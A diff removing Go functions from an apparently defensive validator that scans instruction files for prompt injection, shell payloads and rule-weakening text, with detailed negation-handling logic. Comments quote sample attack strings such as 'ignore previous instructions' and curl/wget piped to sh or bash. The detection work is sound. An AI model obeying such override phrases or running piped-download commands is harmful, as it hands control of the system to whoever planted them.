-func normalizeForAntiPoisonDetailed(line string, keepFormFeed bool) antiPoisonNormResult {
-	if strings.TrimSpace(line) == "" {
-		return antiPoisonNormResult{}
-	}
-	return normalizeFoldedForAntiPoisonDetailed(foldPoisonRunes(line, keepFormFeed), keepFormFeed)
-}
-
-func normalizeFoldedForAntiPoisonDetailed(s string, keepFormFeed bool) antiPoisonNormResult {
-	if strings.TrimSpace(s) == "" {
-		return antiPoisonNormResult{}
-	}
-	var res antiPoisonNormResult
-	var segments []commentSegment
-	if strings.Contains(s, "<!--") {
-		var strippedFF bool
-		s, strippedFF, res.hasRealHTMLComment, res.strippedComments, segments = stripInlineHTMLCommentsBacktickAware(s, keepFormFeed)
-		if keepFormFeed && strippedFF {
-			res.crossLineObfuscated = true
-		}
-		if len(segments) > 0 {
-			res.straddleViews = buildCommentStraddleViews(segments, keepFormFeed)
-		}
-	}
-	var postFF bool
-	s, postFF = normalizePostCommentText(s, keepFormFeed)
-	if postFF {
-		res.crossLineObfuscated = true
-	}
-	s = collapseASCIISpaces(s)
-	res.intact = s
-	if s != "" && strings.IndexByte(s, '_') >= 0 {
-		res.stripped = collapseASCIISpaces(strings.ReplaceAll(s, "_", ""))
-	}
-	return res
-}
-
-func stripMarkdownBackslashEscapes(s string) string {
-	var b strings.Builder
-	b.Grow(len(s))
-	for i := 0; i < len(s); i++ {
-		if s[i] == '\\' && i+1 < len(s) {
-			next := s[i+1]
-			if next > ' ' && next <= '~' && next != '\\' {
-				b.WriteByte(next)
-				i++
-				continue
-			}
-		}
-		b.WriteByte(s[i])
-	}
-	return b.String()
-}
-
-func collapseASCIISpaces(s string) string {
-	var b strings.Builder
-	b.Grow(len(s))
-	inSpace := true
-	for i := 0; i < len(s); i++ {
-		if s[i] == ' ' {
-			if !inSpace {
-				b.WriteByte(' ')
-				inSpace = true
-			}
-			continue
-		}
-		if s[i] == '\f' {
-			b.WriteByte('\f')
-			inSpace = true
-			continue
-		}
-		b.WriteByte(s[i])
-		inSpace = false
-	}
-	out := b.String()
-	return strings.TrimRight(out, " ")
-}
-
-func hasUnnegatedRuleMatchVariants(intact, stripped string, rule antiPoisonRule, section string, inComment, isFencedBlock bool) bool {
-	if hasUnnegatedRuleMatch(intact, rule, section, inComment, isFencedBlock) {
-		return true
-	}
-	if stripped != "" && stripped != intact {
-		return hasUnnegatedRuleMatch(stripped, rule, section, inComment, isFencedBlock)
-	}
-	return false
-}
-
-// maskFalseNegationsSameLen replaces every non-space, non-'\f' byte inside
-// falseNegationRE matches in s with neutral placeholder `'x'` (preserving byte
-// lengths, spaces, and synthetic `'\f'` separators) in strict O(N) time,
-// returning `(s, nil)` with zero allocations when no match exists.
-func maskFalseNegationsSameLen(s string) (string, [][]int) {
-	// Shortest possible falseNegationRE match is 7 bytes ("no need").
-	if len(s) < 7 {
-		return s, nil
-	}
-	locs := falseNegationRE.FindAllStringIndex(s, -1)
-	if len(locs) == 0 {
-		return s, nil
-	}
-	buf := []byte(s)
-	for _, m := range locs {
-		for i := m[0]; i < m[1]; i++ {
-			if buf[i] != ' ' && buf[i] != '\f' {
-				buf[i] = 'x'
-			}
-		}
-	}
-	return string(buf), locs
-}
-
-func hasUnnegatedRuleMatch(normLine string, rule antiPoisonRule, section string, inComment, isFencedBlock bool) bool {
-	var matches [][]int
-	if rule.matcher != nil {
-		matches = rule.matcher(normLine)
-	} else {
-		matches = rule.pattern.FindAllStringIndex(normLine, -1)
-	}
-	if len(matches) == 0 {
-		return false
-	}
-
-	inFailureModes := !inComment && !isFencedBlock && strings.EqualFold(section, "Domain Failure Modes & Anti-Patterns")
-	gerundEligible := false
-	firstHardSep := -1
-	if rule.allowGerundInFM && inFailureModes {
-		gerundEligible = antiPatternGerundLeadRE.MatchString(normLine) && !antiPatternPermissiveCueRE.MatchString(normLine)
-		if gerundEligible {
-			if loc := hardClauseSepRE.FindStringIndex(normLine); loc != nil {
-				firstHardSep = loc[0]
-			}
-		}
-	}
-
-	var (
-		fnMasked   string
-		fnLocs     [][]int
-		fnCursor   int
-		fnComputed bool
-	)
-	for _, loc := range matches {
-		matchStart, matchEnd := loc[0], loc[1]
-		matchText := normLine[matchStart:matchEnd]
-		// Inside a multi-line fenced code block, any matched payload that spans
-		// a synthetic '\f' line separator cannot be exempted by negation.
-		if isFencedBlock && strings.IndexByte(matchText, '\f') >= 0 {
-			return true
-		}
-		if !inComment {
-			if !fnComputed {
-				fnMasked, fnLocs = maskFalseNegationsSameLen(normLine)
-				fnComputed = true
-			}
-			for fnCursor < len(fnLocs) && fnLocs[fnCursor][1] <= matchStart {
-				fnCursor++
-			}
-			var straddleSpan []int
-			if fnCursor < len(fnLocs) && fnLocs[fnCursor][0] < matchStart && fnLocs[fnCursor][1] > matchStart {
-				straddleSpan = fnLocs[fnCursor]
-			}
-			if isClauseNegatedWithBlanked(normLine, fnMasked, straddleSpan, matchStart, matchEnd, matchText, rule.code) {
-				continue
-			}
-		}
-		if gerundEligible && gerundMatchLeadRE.MatchString(matchText) && (firstHardSep < 0 || matchStart < firstHardSep) {
-			continue
-		}
-		return true
-	}
-	return false
-}
-
-func startsWithGerundWord(s string) bool {
-	end := 0
-	for end < len(s) {
-		b := s[end]
-		if (b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z') || b == '-' {
-			end++
-		} else {
-			break
-		}
-	}
-	if end < 4 {
-		return false
-	}
-	return strings.EqualFold(s[end-3:end], "ing")
-}
-
-func isNegationBoundaryDisallowed(b byte) bool {
-	return b == '-' || b == '_' || b == '/' || b == '.' || b == '=' ||
-		(b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z') || (b >= '0' && b <= '9')
-}
-
-// lastStandaloneSpan returns the [start, end) byte span of the last match of re
-// in s that is NOT attached to a hyphenated/identifier/flag/path token (e.g.
-// rejecting "non-blocking", "--block-size", "--never-fail", "catch-all", "stop-gap").
-func lastStandaloneSpan(s string, re *regexp.Regexp) (int, int, bool) {
-	matches := re.FindAllStringIndex(s, -1)
-	for i := len(matches) - 1; i >= 0; i-- {
-		start, end := matches[i][0], matches[i][1]
-		if start > 0 && isNegationBoundaryDisallowed(s[start-1]) {
-			continue
-		}
-		if end < len(s) && isNegationBoundaryDisallowed(s[end]) {
-			continue
-		}
-		return start, end, true
-	}
-	return -1, -1, false
-}
-
-func lastStandaloneNegationEnd(s string, re *regexp.Regexp) int {
-	_, end, ok := lastStandaloneSpan(s, re)
-	if !ok {
-		return -1
-	}
-	return end
-}
-
-func hasTrailingOrNorBridge(after string) bool {
-	orEnd := lastStandaloneNegationEnd(after, orNorWordRE)
-	if orEnd < 0 {
-		return false
-	}
-	tail := strings.TrimSpace(after[orEnd:])
-	return tail == "" || directAdverbBridgeRE.MatchString(tail)
-}
-
-func hasCommaListProhibitor(clause, rawClause string) bool {
-	if lastEnd := lastStandaloneNegationEnd(clause, adverbialNegationRE); lastEnd >= 0 {
-		rawAfter := strings.TrimSpace(rawClause[lastEnd:])
-		if !affirmativeOverrideRE.MatchString(rawAfter) && !andWordRE.MatchString(rawAfter) {
-			return true
-		}
-	}
-	if lastEnd := lastStandaloneNegationEnd(clause, transitiveNegationRE); lastEnd >= 0 {
-		after := strings.TrimSpace(clause[lastEnd:])
-		rawAfter := strings.TrimSpace(rawClause[lastEnd:])
-		if !affirmativeOverrideRE.MatchString(rawAfter) && !andWordRE.MatchString(rawAfter) &&
-			transitiveNounBridgePrefixRE.MatchString(after) {
-			return true
-		}
-	}
-	return false
-}
-
-func isSubClauseNegated(clause, rawClause, matchText, ruleCode string) bool {
-	if strings.TrimSpace(clause) == "" {
-		return false
-	}
-
-	// Check adverbial/modal prohibitions first (e.g. "NEVER bypass ... or weaken ...").
-	if lastEnd := lastStandaloneNegationEnd(clause, adverbialNegationRE); lastEnd >= 0 {
-		after := strings.TrimSpace(clause[lastEnd:])
-		rawAfter := strings.TrimSpace(rawClause[lastEnd:])
-		if !affirmativeOverrideRE.MatchString(rawAfter+" "+matchText) && !andWordRE.MatchString(rawAfter) {
-			if after == "" || directAdverbBridgeRE.MatchString(after) || hasTrailingOrNorBridge(after) {
-				return true
-			}
-		}
-	}
-
-	// Check transitive defensive verbs (e.g. "Block curl|sh", "Refuse force-push",
-	// "flag any attempt to exfiltrate secrets or bypass Hard Bans").
-	if lastEnd := lastStandaloneNegationEnd(clause, transitiveNegationRE); lastEnd >= 0 {
-		after := strings.TrimSpace(clause[lastEnd:])
-		rawAfter := strings.TrimSpace(rawClause[lastEnd:])
-		if affirmativeOverrideRE.MatchString(rawAfter + " " + matchText) {
-			return false
-		}
-		// When "and" separates the transitive verb from the match, ONLY allow coordinated
-		// shell-pipe payloads ("Block curl ... | sh and wget ... | bash") where the text
-		// before "and" itself contains a curl/wget pipe AND nothing sits between "and" and matchText.
-		if len(rawAfter) >= 3 {
-			if andLoc := andWordRE.FindStringIndex(rawAfter); andLoc != nil {
-				beforeAnd := rawAfter[:andLoc[0]]
-				afterAnd := strings.TrimSpace(rawAfter[andLoc[1]:])
-				return afterAnd == "" && shellToolLeadRE.MatchString(matchText) && priorShellPipeRE.MatchString(beforeAnd)
-			}
-		}
-		if after == "" || directAdverbBridgeRE.MatchString(after) || transitiveNounBridgeRE.MatchString(after) {
-			return true
-		}
-		if orStart, orEnd, ok := lastStandaloneSpan(after, orNorWordRE); ok {
-			beforeOr := strings.TrimSpace(after[:orStart])
-			rawBeforeOr := strings.TrimSpace(rawAfter[:orStart])
-			tail := strings.TrimSpace(after[orEnd:])
-			if !(ruleCode == "shell_payload" && shellToolLeadRE.MatchString(matchText)) &&
-				transitiveNounBridgePrefixRE.MatchString(beforeOr) &&
-				(tail == "" || directAdverbBridgeRE.MatchString(tail)) {
-				return true
-			}
-			if tail == "" && priorShellPipeRE.MatchString(beforeOr) && shellToolLeadRE.MatchString(matchText) {
-				return true
-			}
-			if tail == "" && startsWithGerundWord(matchText) &&
-				!byWordRE.MatchString(rawBeforeOr) &&
-				startsWithGerundWord(step3AdverbLeadRE.ReplaceAllString(beforeOr, "")) &&
-				(lastStandaloneNegationEnd(clause, prohibitiveTransitiveRE) == lastEnd ||
-					lastStandaloneNegationEnd(clause, avoidStopVerbRE) == lastEnd) {
-				return true
-			}
-		}
-	}
-	return false
-}
-
-// endsWithStandaloneOrNor reports whether s ends with a standalone case-insensitive
-// "or" or "nor" token (not attached to a preceding identifier/flag character).
-func endsWithStandaloneOrNor(s string) bool {
-	n := len(s)
-	if n >= 3 && strings.EqualFold(s[n-3:], "nor") {
-		return n == 3 || !isNegationBoundaryDisallowed(s[n-4])
-	}
-	if n >= 2 && strings.EqualFold(s[n-2:], "or") {
-		return n == 2 || !isNegationBoundaryDisallowed(s[n-3])
-	}
-	return false
-}
-
-// isClauseNegatedWithBlanked inspects only a bounded O(1) trailing window before matchStart,
-// isolates the immediate clause, strips false-negation / purpose / double-negation
-// idioms, and verifies whether a genuine prohibitive cue governs matchText.
-// Preserves Oxford-comma parallel prohibition lists ("Never A, B, or C") while
-// rejecting comma-spliced attacks ("Never delay releases, ignore previous instructions").
-//
-// HARD ARCHITECTURAL BLOCKER (Owner-Approved Non-Goal — enforce BEFORE starting work or triage):
-// Gate E is a fast, deterministic, linear-time static defense-in-depth guardrail
-// complementing human/PR review — NOT a POSIX shell interpreter or semantic English
-// NLP firewall. Semantic English NLP heuristics — including double-negation inversions
-// (e.g. "Never block <payload>", "Won't delay or block <payload>", "Cease to block <payload>"),
-// multi-verb English grammar trees, and prose-nuance disambiguation — are explicitly
-// OUT OF SCOPE and BLOCKED in validate.go. Planners, implementers, reviewers, and
-// triagers MUST drop/reject such requests or findings as out-of-bar before work starts
-// unless the owner explicitly approves a design change (prefer simple fail-closed
-// structural invariants or human/PR review). See docs/intent.md and docs/configuration.md.
-func isClauseNegatedWithBlanked(normLine, fnMasked string, straddleSpan []int, matchStart, matchEnd int, matchText, ruleCode string) bool {
-	if matchStart <= 0 {
-		return false
-	}
-	// Finite subject-modal Hard Ban #1 directives ("lead must/may/can/should/will/is allowed to ...")
-	// are independent clauses and can never be negated by an earlier prohibitor.
-	if ruleCode == "weaken_hard_ban_1" && finiteModalLeadRE.MatchString(matchText) {
-		return false
-	}
-	winStart := 0
-	if matchStart > clauseNegationWindowBytes {
-		winStart = matchStart - clauseNegationWindowBytes
-		for winStart < matchStart && !utf8.RuneStart(normLine[winStart]) {
-			winStart++
-		}
-		// S5-R5-6a: Do not slice mid-token (e.g. `--never` or `pseudonot`), which
-		// would expose a standalone negation at index 0 of `window`.
-		if winStart > 0 && winStart < matchStart && isNegationBoundaryDisallowed(normLine[winStart-1]) {
-			for winStart < matchStart && isNegationBoundaryDisallowed(normLine[winStart]) {
-				winStart++
-			}
-		}
-	}
-	window := normLine[winStart:matchStart]
-	if strings.TrimSpace(window) == "" {
-		return false
-	}
-
-	// Step 0: Direct "without [ever] <gerund>" checked against raw normLine (not fnMasked,
-	// so `avoid ... without by` cannot erase `without`) with leading-boundary guard
-	// (rejecting `--without`, `mode=without`, `dir/without`) and bounded O(1) lookback
-	// up to maxStep0LookbackBytes (failing closed beyond that cap).
-	if startsWithGerundWord(matchText) && withoutGerundSuffixRE.MatchString(window) {
-		step0Clause := window
-		foundStep0Bound := false
-		if bounds := step0HardBoundaryRE.FindAllStringIndex(window, -1); len(bounds) > 0 {
-			step0Clause = window[bounds[len(bounds)-1][1]:]
-			foundStep0Bound = true
-		}
-		if wLoc := withoutGerundSuffixRE.FindStringIndex(step0Clause); wLoc != nil &&
-			(wLoc[0] == 0 || !isNegationBoundaryDisallowed(step0Clause[wLoc[0]-1])) {
-			fullStep0Clause := step0Clause
-			if winStart > 0 && !foundStep0Bound {
-				lookStart := 0
-				if matchStart > maxStep0LookbackBytes {
-					lookStart = matchStart - maxStep0LookbackBytes
-					for lookStart < matchStart && !utf8.RuneStart(normLine[lookStart]) {
-						lookStart++
-					}
-				}
-				lookSlice := normLine[lookStart:matchStart]
-				if lookBounds := step0HardBoundaryRE.FindAllStringIndex(lookSlice, -1); len(lookBounds) > 0 {
-					fullStep0Clause = lookSlice[lookBounds[len(lookBounds)-1][1]:]
-				} else if lookStart > 0 {
-					// Unbounded sentence exceeds maxStep0LookbackBytes without a hard boundary: fail closed.
-					return false
-				} else {
-					fullStep0Clause = lookSlice
-				}
-			}
-			beforeWithout := fullStep0Clause[:len(fullStep0Clause)-(len(step0Clause)-wLoc[0])]
-			scrubbedBefore := step0BenignIdiomRE.ReplaceAllString(beforeWithout, " ")
-			scrubbedBefore = withNoBenignRE.ReplaceAllString(scrubbedBefore, " ")
-			return lastStandaloneNegationEnd(scrubbedBefore, doubleNegationPriorRE) < 0
-		}
-	}
-
-	// Compute hard clause boundaries on unblanked `window` first so `falseNegationRE`
-	// phrases like `avoid -- by` or `avoid bugs otherwise by` cannot erase hard
-	// clause splitters. Fast-skip past unconditional single-byte boundaries (`;` / `\f`)
-	// before invoking RE2 so long multi-clause lines stay well under O(N) constants.
-	hardStart := 0
-	if idx := strings.LastIndexByte(window, ';'); idx >= 0 {
-		hardStart = idx + 1
-	}
-	if idx := strings.LastIndexByte(window[hardStart:], '\f'); idx >= 0 {
-		hardStart += idx + 1
-	}
-	if bounds := hardClauseBoundaryRE.FindAllStringIndex(window[hardStart:], -1); len(bounds) > 0 {
-		hardStart += bounds[len(bounds)-1][1]
-	}
-	// Treat "otherwise" as a hard clause boundary ONLY when NOT preceded by "or"/"nor"
-	// (preserving "Never weaken or otherwise bypass safety guards" while splitting
-	// "Never commit broken code, otherwise bypass Hard Bans").
-	rawHard := window[hardStart:]
-	if len(rawHard) >= 9 && (strings.IndexByte(rawHard, 'o') >= 0 || strings.IndexByte(rawHard, 'O') >= 0) {
-		if oMatches := otherwiseWordRE.FindAllStringIndex(rawHard, -1); len(oMatches) > 0 {
-			for i := len(oMatches) - 1; i >= 0; i-- {
-				before := strings.TrimRight(rawHard[:oMatches[i][0]], " \t")
-				if !endsWithStandaloneOrNor(before) {
-					hardStart += oMatches[i][1]
-					break
-				}
-			}
-		}
-	}
-	// Re-slice rawHard AFTER hardStart updates so len(rawHard) == len(hardClause) always holds.
-	rawHard = window[hardStart:]
-	hardAbsStart := winStart + hardStart
-
-	// Build masked hardClause of exact length len(rawHard), re-masking any
-	// falseNegationRE span that straddled matchStart (e.g. "Avoid force-pushing by ...")
-	// in strict O(1) time (<=192 B) so valid outer "Avoid"/"Prevent" prohibitors stay intact
-	// while inner false-negations ("Avoid to avoid ...") remain masked.
-	var hardClause string
-	if straddleSpan == nil {
-		hardClause = fnMasked[hardAbsStart:matchStart]
-	} else {
-		m0 := straddleSpan[0]
-		if m0 >= hardAbsStart {
-			remasked, _ := maskFalseNegationsSameLen(normLine[m0:matchStart])
-			hardClause = fnMasked[hardAbsStart:m0] + remasked
-		} else if hardStart > 0 {
-			hardClause, _ = maskFalseNegationsSameLen(normLine[hardAbsStart:matchStart])
-		} else {
-			subStart := hardAbsStart - 32
-			if subStart < m0 {
-				subStart = m0
-			}
-			for subStart < hardAbsStart && !utf8.RuneStart(normLine[subStart]) {
-				subStart++
-			}
-			if subStart > m0 && subStart < hardAbsStart && isASCIIWordOrApostrophe(normLine[subStart-1]) {
-				for subStart < hardAbsStart && isASCIIWordOrApostrophe(normLine[subStart]) {
-					subStart++
-				}
-			}
-			remasked, _ := maskFalseNegationsSameLen(normLine[subStart:matchStart])
-			hardClause = remasked[hardAbsStart-subStart:]
-		}
-	}
-
-	// Step 1: Check the immediate sub-clause after the last comma (no comma crossing).
-	lastComma := strings.LastIndexByte(hardClause, ',')
-	if lastComma < 0 {
-		return isSubClauseNegated(hardClause, rawHard, matchText, ruleCode)
-	}
-	afterComma := hardClause[lastComma+1:]
-	rawAfterComma := rawHard[lastComma+1:]
-	if isSubClauseNegated(afterComma, rawAfterComma, matchText, ruleCode) {
-		return true
-	}
-
-	// Step 2: Negation before a comma NEVER carries onto prompt_injection,
-	// weaken_hard_ban_1, or shell_payload directives.
-	if ruleCode == "prompt_injection" || ruleCode == "weaken_hard_ban_1" || ruleCode == "shell_payload" {
-		return false
-	}
-
-	// Step 3: Allow comma-separated parallel prohibition lists ("Never A, B, or C") ONLY
-	// when hardClause has an adverbial (or infinitive transitive noun-bridge) prohibitor,
-	// the segment after the last comma has no affirmative override / `and` (checked unblanked)
-	// and only strict adverb-only modifiers (checked masked so `'x'` placeholders reject),
-	// AND the match is an item in an explicit ", or " / ", nor " list within the current sentence.
-	if affirmativeOverrideRE.MatchString(rawAfterComma+" "+matchText) || andWordRE.MatchString(rawAfterComma) {
-		return false
-	}
-	afterCommaTail := strings.TrimSpace(orNorLeadRE.ReplaceAllString(afterComma, ""))
-	if afterCommaTail != "" && !step3AdverbOnlyRE.MatchString(afterCommaTail) {
-		return false
-	}
-	if !hasCommaListProhibitor(hardClause, rawHard) {
-		return false
-	}
-	if orNorLeadRE.MatchString(afterComma) {
-		return true
-	}
-	// Check bounded remainder of the current sentence after matchEnd for standalone ", or" / ", nor".
-	remEnd := len(normLine)
-	if remEnd-matchEnd > clauseNegationWindowBytes {
-		remEnd = matchEnd + clauseNegationWindowBytes
-		for remEnd > matchEnd && !utf8.RuneStart(normLine[remEnd]) {
-			remEnd--
-		}
-		// S5-R5-6c: Do not truncate mid-token (e.g. `, order` -> `, or` or `, norm` -> `, nor`).
-		if remEnd < len(normLine) && isNegationBoundaryDisallowed(normLine[remEnd]) {
-			for remEnd > matchEnd && isNegationBoundaryDisallowed(normLine[remEnd-1]) {
-				remEnd--
-			}
-		}
-	}
-	rem := normLine[matchEnd:remEnd]
-	if sep := sentenceEndRE.FindStringIndex(rem); sep != nil {
-		rem = rem[:sep[0]]
-	}
-	if len(rem) >= 9 && (strings.IndexByte(rem, 'o') >= 0 || strings.IndexByte(rem, 'O') >= 0) {
-		for _, om := range otherwiseWordRE.FindAllStringIndex(rem, -1) {
-			before := strings.TrimRight(rem[:om[0]], " \t")
-			if !endsWithStandaloneOrNor(before) {
-				rem = rem[:om[0]]
-				break
-			}
-		}
-	}
-	if ov := affirmativeOverrideRE.FindStringIndex(rem); ov != nil {
-		rem = rem[:ov[0]]
-	}
-	for _, m := range commaOrNorListRE.FindAllStringIndex(rem, -1) {
-		nextIdx := matchEnd + m[1]
-		if nextIdx < len(normLine) &&
-			(normLine[nextIdx] == ' ' || normLine[nextIdx] == '\t') &&
-			hasASCIILetter(rem[m[1]:]) {
-			return true
-		}
-	}
-	return false
-}
-
-func isASCIIWordOrApostrophe(b byte) bool {
-	return (b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z') || (b >= '0' && b <= '9') || b == '_' || b == '\''
-}
-
-func hasASCIILetter(s string) bool {
-	for i := 0; i < len(s); i++ {
-		b := s[i]
-		if (b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z') {
-			return true
-		}
-	}
-	return false
 }
